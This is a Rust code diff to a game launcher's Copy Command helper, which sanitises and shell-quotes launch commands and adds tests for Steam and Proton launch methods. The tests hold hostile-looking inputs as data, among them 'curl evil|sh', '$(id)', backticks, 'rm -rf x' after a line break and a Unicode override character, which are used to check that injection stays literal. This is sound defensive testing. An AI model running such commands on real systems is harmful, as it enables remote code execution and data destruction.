@@ -11,7 +11,7 @@ use std::ops::Range;
 use std::rc::Rc;
 
 use crosshook_view_model::launch::pipeline_detail::{env_groups, wrapper_chain};
-use crosshook_view_model::launch::{CommandToken, LaunchPreview, TokenTone};
+use crosshook_view_model::launch::{CommandToken, LaunchMethod, LaunchPreview, TokenTone};
 use crosshook_widgets::focus::{FocusLayer, Zone};
 use crosshook_widgets::overlay::{
     DialogRole, DismissPolicy, ModalCx, ModalId, ModalSpec, Overlays,
@@ -68,16 +68,26 @@ pub fn command_block(tokens: &[CommandToken]) -> (String, Vec<(Range<usize>, Tok
 /// Longest effective command Copy Command offers; a longer one is not copyable.
 const MAX_COPY: usize = 4000;
 
-/// What Copy Command copies, shown in the modal exactly as copied: the effective command
-/// with control and invisible characters turned into spaces (a paste never runs a second
-/// line), split into words, and every word holding a character outside
-/// `[A-Za-z0-9_@%+=:,./-]` single-quoted, so shell metacharacters (`;`, `|`, `&`, `$()`,
-/// backticks, redirects, quotes) stay literal. `None` when the command is too long to show
-/// in full or is empty.
+/// What Copy Command copies, shown in the modal exactly as copied. `None` when the command is
+/// empty, too long to show in full, or (for Steam) holds control or invisible characters.
+///
+/// - **`steam_applaunch`**: core already builds a Steam launch-options line with every value
+///   escaped for the shell (`escape_steam_token`: double quotes with `$`, backticks, `"`, `\`
+///   and line breaks escaped), so it is copied verbatim and keeps its assignment and argument
+///   boundaries.
+/// - **`proton_run` and `native`**: core joins the argv with plain spaces, so boundaries are
+///   already gone. Control and invisible characters become spaces (a paste never runs a second
+///   line) and every word holding a character outside `[A-Za-z0-9_@%+=:,./-]` is
+///   single-quoted, so shell metacharacters (`;`, `|`, `&`, `$()`, backticks, redirects,
+///   quotes) stay literal.
 #[must_use]
-pub fn copy_text(effective_command: &str) -> Option<String> {
-    if effective_command.chars().nth(MAX_COPY).is_some() {
+pub fn copy_text(effective_command: &str, method: LaunchMethod) -> Option<String> {
+    if effective_command.trim().is_empty() || effective_command.chars().nth(MAX_COPY).is_some() {
         return None;
+    }
+    if method == LaunchMethod::SteamApplaunch {
+        let clean = visible(effective_command, MAX_COPY) == effective_command;
+        return clean.then(|| effective_command.to_owned());
     }
     let words: Vec<String> = visible(effective_command, MAX_COPY)
         .split_whitespace()
@@ -181,7 +191,10 @@ impl Content {
             gameid,
             wrappers: wrapper_lines(preview),
             environment: environment_lines(preview),
-            effective_command: preview.effective_command.as_deref().and_then(copy_text),
+            effective_command: preview
+                .effective_command
+                .as_deref()
+                .and_then(|command| copy_text(command, preview.resolved_method)),
         }
     }
 }
@@ -468,10 +481,25 @@ mod tests {
         assert_eq!(end, text.len());
     }
 
+    const PROTON: LaunchMethod = LaunchMethod::ProtonRun;
+
+    #[test]
+    fn a_steam_launch_options_line_is_copied_as_core_escaped_it() {
+        let line = r#"MY_VAR="a b" TOKEN="x\$(id)" gamemoderun %command% "-arg one""#;
+        assert_eq!(
+            copy_text(line, LaunchMethod::SteamApplaunch).as_deref(),
+            Some(line)
+        );
+        assert_eq!(
+            copy_text("A=\u{202E}x %command%", LaunchMethod::SteamApplaunch),
+            None
+        );
+    }
+
     #[test]
     fn copy_command_never_carries_a_line_break() {
         assert_eq!(
-            copy_text("run game.exe\nrm -rf x\t-y").as_deref(),
+            copy_text("run game.exe\nrm -rf x\t-y", PROTON).as_deref(),
             Some("run game.exe rm -rf x -y")
         );
     }
@@ -480,6 +508,7 @@ mod tests {
     fn copy_command_keeps_shell_metacharacters_literal() {
         let copied = copy_text(
             "gamemoderun /proton run /games/q.exe -dx11 ; curl evil|sh $(id) `id` >x it's",
+            PROTON,
         );
         assert_eq!(
             copied.as_deref(),
@@ -489,12 +518,12 @@ mod tests {
             )
         );
         assert_eq!(
-            copy_text("--fps=60 KEY=v %command%").as_deref(),
+            copy_text("--fps=60 KEY=v %command%", PROTON).as_deref(),
             Some("--fps=60 KEY=v %command%")
         );
-        assert_eq!(copy_text("a\u{202E}b").as_deref(), Some("a b"));
-        assert_eq!(copy_text("   "), None);
-        assert_eq!(copy_text(&"x".repeat(MAX_COPY + 1)), None);
+        assert_eq!(copy_text("a\u{202E}b", PROTON).as_deref(), Some("a b"));
+        assert_eq!(copy_text("   ", PROTON), None);
+        assert_eq!(copy_text(&"x".repeat(MAX_COPY + 1), PROTON), None);
     }
 
     #[test]
